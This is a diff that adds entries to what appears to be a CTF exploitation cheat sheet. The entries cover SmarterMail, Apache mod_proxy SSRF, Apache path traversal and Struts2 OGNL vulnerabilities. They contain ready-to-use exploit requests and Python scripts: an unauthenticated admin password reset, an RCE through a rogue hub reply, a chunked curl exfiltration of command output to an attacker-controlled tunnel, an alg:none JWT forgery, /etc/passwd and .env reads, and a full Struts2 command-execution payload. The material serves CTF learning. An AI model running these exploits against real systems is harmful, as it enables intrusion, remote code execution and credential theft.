@@ -26,6 +26,10 @@ Specific CVEs and vulnerability patterns. For Node.js CVEs (flatnest, Happy-DOM)
 - [CVE-2024-22120: Zabbix Time-Based Blind SQLi (Watcher HTB)](#cve-2024-22120-zabbix-time-based-blind-sqli-watcher-htb)
 - [CVE-2012-0053: Apache HttpOnly Cookie Leak via 400 Bad Request (RC3 CTF 2016)](#cve-2012-0053-apache-httponly-cookie-leak-via-400-bad-request-rc3-ctf-2016)
 - [CVE-2014-9734: WordPress RevSlider Upload + MySQL load_file() SSH Pivot (TAMUctf 2019)](#cve-2014-9734-wordpress-revslider-upload--mysql-load_file-ssh-pivot-tamuctf-2019)
+- [CVE-2026-23760 / CVE-2026-24423: SmarterMail SysAdmin Reset + ConnectToHub RCE (ASEAN CTF 2026)](#cve-2026-23760--cve-2026-24423-smartermail-sysadmin-reset--connecttohub-rce-asean-ctf-2026)
+- [CVE-2021-40438: Apache mod_proxy SSRF (ASEAN CTF 2026)](#cve-2021-40438-apache-mod_proxy-ssrf-asean-ctf-2026)
+- [CVE-2021-41773: Apache Path Traversal to Config Creds (ASEAN CTF 2026)](#cve-2021-41773-apache-path-traversal-to-config-creds-asean-ctf-2026)
+- [Struts2 S2-045 / S2-016: Content-Type OGNL RCE (ASEAN CTF 2026)](#struts2-s2-045--s2-016-content-type-ognl-rce-asean-ctf-2026)
 - [Detection Checklist](#detection-checklist)
 
 ---
@@ -353,6 +357,188 @@ ssh -i rsa.key root@172.30.0.3
 
 ---
 
+---
+
+## CVE-2026-23760 / CVE-2026-24423: SmarterMail SysAdmin Reset + ConnectToHub RCE (ASEAN CTF 2026)
+
+**Affected (as seen):** SmarterTools SmarterMail 100.0.9504 (build 9504, Jan 8 2026).
+
+**CVE-2026-23760 — unauthenticated SysAdmin password reset.** `OldPassword` is not validated when `IsSysAdmin` is `"true"`:
+
+```http
+POST /api/v1/auth/force-reset-password HTTP/1.1
+Host: target:10020
+Content-Type: application/json
+
+{"IsSysAdmin":"true","OldPassword":"x","Username":"admin","NewPassword":"<new>","ConfirmPassword":"<new>"}
+```
+
+**CVE-2026-24423 — unauthenticated ConnectToHub RCE.** The target treats `hubAddress` as a trusted hub and POSTs its setup request to it; the hub's JSON reply controls a mounted command:
+
+```http
+POST /api/v1/settings/sysadmin/connect-to-hub HTTP/1.1
+Host: target:10020
+Content-Type: application/json
+
+{"hubAddress":"http://<attacker-hub-or-tunnel>/","oneTimePassword":"test","nodeName":"x"}
+```
+
+The target calls `POST <hubAddress>/web/api/node-management/setup-initial-connection`. Reply with:
+
+```json
+{
+  "ClusterID": "f0e12780-f462-4b51-a7db-149f1d56209c",
+  "SharedSecret": "vulncheck",
+  "TargetHubs": {"a": "b"},
+  "IsStandby": false,
+  "SystemMount": {
+    "Enabled": true,
+    "ReadOnly": false,
+    "MountPath": "/tmp/<fresh-dir>",
+    "CommandMount": "<shell command>",
+    "UseArgumentsInCommand": false
+  },
+  "SystemAdminUsernames": ["admin"]
+}
+```
+
+`SystemMount.CommandMount` is executed through `/bin/bash -c "<CommandMount>"`. In the challenge the admin's system-message template (`/app/SystemData/settings.json`, key `TWO_FACTOR_REQUEST`) held flag part 1, and `/app/flag.txt` held part 2.
+
+**Exfil pattern:** serve a tiny HTTP server, expose it with a tunnel (e.g. `cloudflared tunnel --url http://127.0.0.1:<port>`), trigger `connect-to-hub`, and have the command callback chunks back:
+
+```bash
+b=$( (<inner cmd>) 2>&1 | gzip -c | base64 -w0 | tr +/ -_ )
+curl -ks --max-time 12 'http://<hub>/leak?a='${b:0:4000}
+curl -ks --max-time 12 'http://<hub>/leak?b='${b:4000:4000}
+# ... more chunks; server joins a..e, urlsafe-b64 decode, zlib decompress
+```
+
+**Pitfalls:**
+- `CommandMount` must not contain double quotes (`"`) — they break the JSON and the `bash -c` quoting. Use single quotes or avoid quoting.
+- `MountPath` is sticky per path (once a mount is used, reuse fails or misbehaves) — pick a fresh existing directory each request.
+- Quick-tunnel DNS can take 15–60 s; test the tunnel URL before triggering. Avoid ports blocked locally.
+- The trigger may return HTTP 400 even when the hub interaction and command succeeded; check the callback side.
+- When reading `settings.json` from the app directory, also check `.bak` / `Archived Data` copies.
+
+**References:** ASEAN CTF 2026 — Mail Server (SmarterMail 100.0.9504, ctfplayer, `/app/flag.txt` 0444).
+
+---
+
+## CVE-2021-40438: Apache mod_proxy SSRF (ASEAN CTF 2026)
+
+**Affected:** Apache httpd < 2.4.49 with `mod_proxy` (challenge ran Apache/2.4.48 (Unix) behind nginx). A crafted `unix:` URL in the request target makes `mod_proxy` connect to an arbitrary host:port, from the loopback the server sees.
+
+```http
+GET /?unix:AAAAAAAA...|http://127.0.0.1:8080/api/admin/flag HTTP/1.1
+Host: target:10060
+Authorization: Bearer <token>
+Connection: close
+```
+
+- The padding between `unix:` and `|` must be long enough to pass the URL parser into the proxy path. In the challenge 1024 failed, 4096–7701 worked (6000 is a good default), and ≥8192 hit Apache's `414 Request-URI Too Long` (limit ~8190).
+- Plain `GET /` without a query was served by a different backend (nginx/Python), so make sure the SSRF request goes to the Apache front (in this setup: query string / non-standard method).
+- Headers from the outer request (e.g. `Authorization: Bearer ...`) are forwarded to the internal service.
+
+```python
+import socket
+
+def ssrf(path, pad=6000, host=("3.1.224.56", 10060), headers=None, timeout=15):
+    target = "/?unix:" + "A" * pad + "|http://127.0.0.1:8080" + path
+    hdrs = {"Host": f"{host[0]}:{host[1]}", "Connection": "close"}
+    hdrs.update(headers or {})
+    req = f"GET {target} HTTP/1.1\r\n" + "".join(f"{k}: {v}\r\n" for k, v in hdrs.items()) + "\r\n"
+    s = socket.create_connection(host, timeout=timeout)
+    s.sendall(req.encode())
+    data = b""
+    while True:
+        chunk = s.recv(65536)
+        if not chunk: break
+        data += chunk
+    return data.split(b"\r\n\r\n", 1)[1]
+
+# Discovery: /robots.txt and /gateway-status.json leaked loopback services
+# (8000 portal, 8080 internal ops API, 8085 legacy XML-RPC).
+```
+
+**Chain with `alg:none` JWT.** The internal API's JWT middleware accepted an unsigned token. Forge:
+
+```python
+import base64, json, time
+
+def b64(o):
+    return base64.urlsafe_b64encode(json.dumps(o, separators=(",", ":")).encode()).rstrip(b"=").decode()
+
+token = (b64({"alg": "none", "typ": "JWT"}) + "." +
+         b64({"sub": "admin", "username": "admin", "role": "admin",
+              "admin": True, "is_admin": True, "exp": int(time.time()) + 3600}) + ".")
+print(ssrf("/api/admin/flag", headers={"Authorization": "Bearer " + token}).decode())
+```
+
+**Key insight:** CVE-2021-40438 turns a simple Apache front-end into a loopback SSRF; pair it with any internal-only auth bypass (here JWT `alg:none`) to reach admin endpoints. `alg:none` -> empty signature accepted; HS256/RS256 with garbage rejected means the verifier dispatches on the attacker-chosen `alg` header.
+
+**References:** ASEAN CTF 2026 — None Shall Pass.
+
+---
+
+## CVE-2021-41773: Apache Path Traversal to Config Creds (ASEAN CTF 2026)
+
+**Affected:** Apache 2.4.49 (and partly 2.4.50). Path normalization bug allows `.%2e` segments to escape an aliased directory; requires the alias (e.g. `/icons/`) to be accessible.
+
+```bash
+# confirm traversal
+curl -s --path-as-is 'http://target:10100/icons/.%2e/.%2e/.%2e/.%2e/etc/passwd'
+
+# read web app configs (creds, DB host, notes)
+curl -s --path-as-is 'http://target:10100/icons/.%2e/.%2e/.%2e/.%2e/opt/webapp/.env'
+```
+
+In the challenge, `.env` gave `novacorp_sync / SyncW4r3h0us3!2026` with `DB_HOST=host1-mssql`, `InventoryDB`; `.env.legacy` and failover notes held **decoy** credentials that failed login. Use `--path-as-is` (or raw HTTP) so the client does not normalize `.%2e`.
+
+**Key insight:** After a traversal leak, always validate the recovered credentials against the real service and ignore stale/backup configs. The database credential then feeds the **MSSQL linked-server pivot** — see [mssql-linked-pivot.md](mssql-linked-pivot.md).
+
+**References:** ASEAN CTF 2026 — NovaCorp Linked Pivot.
+
+---
+
+## Struts2 S2-045 / S2-016: Content-Type OGNL RCE (ASEAN CTF 2026)
+
+**Pattern:** Apache Struts2 app with `.action` endpoints and a param/workflow interceptor that parses the request `Content-Type` with OGNL. Injecting `%{...}` into `Content-Type` executes Java expressions server-side (S2-045 / CVE-2017-5638 technique; the challenge flag text called it S2-016/CVE-2013-2251). Use `ProcessBuilder` to run `bash -c`, read stdout, and copy it into the HTTP response with `IOUtils.copy`.
+
+```python
+import subprocess
+
+def s2045(cmd, url="http://target:10090/index.action"):
+    payload = (
+        "%{(#_='multipart/form-data')."
+        "(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)."
+        "(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container'])."
+        "(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class))."
+        "(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear())."
+        "(#context.setMemberAccess(#dm))))."
+        f"(#cmd='{cmd}')."
+        "(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win')))."
+        "(#cmds=(#iswin?{'cmd.exe','/c',#cmd}:{'/bin/bash','-c',#cmd}))."
+        "(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true))."
+        "(#process=#p.start())."
+        "(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream()))."
+        "(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}"
+    )
+    out = subprocess.run(["curl", "-sS", "-m", "30", url, "-H", "Content-Type: " + payload],
+                         capture_output=True)
+    return out.stdout.decode(errors="replace")
+
+print(s2045("id; ls -la /app; cat /app/flag.txt"))
+```
+
+**Notes:**
+- Recon earlier in the challenge (open `/archive/legacy-backup/` index, Tomcat `users.xml.bak`, manager creds, `/portal/officer/` Basic auth) was all a dead end; the exploitable surface was the `.action` endpoint's `Content-Type`.
+- The shell may be wrapped by `rbash` (redirection/find blocked, `ls`/`cat` fine), so keep commands simple.
+- The response body is raw command stdout after the OGNL error/message; parse out the flag line.
+
+**References:** ASEAN CTF 2026 — Naval Struts.
+
+---
+
 ## Detection Checklist
 
 1. **Framework versions** in `package.json`, `requirements.txt`, `Dockerfile`
@@ -365,3 +551,7 @@ ssh -i rsa.key root@172.30.0.3
 8. **GitLab with SAML SSO** — check version for ruby-saml CVE-2024-45409
 9. **PaperCut NG** — check for `/app?service=page/SetupCompleted` unauthenticated access
 10. **Zabbix trapper port** (10051) — audit log SQLi via `clientip` field
+11. **SmarterMail 100.x** — probe `/api/v1/auth/force-reset-password` (`IsSysAdmin`) and `/api/v1/settings/sysadmin/connect-to-hub`
+12. **Apache 2.4.48** — CVE-2021-40438: `/?unix:<pad>|http://127.0.0.1:...` SSRF
+13. **Apache 2.4.49/2.4.50** — CVE-2021-41773: `.%2e` traversal under an alias
+14. **Struts2 `.action`** — Content-Type OGNL `%{(#_=...)}` RCE
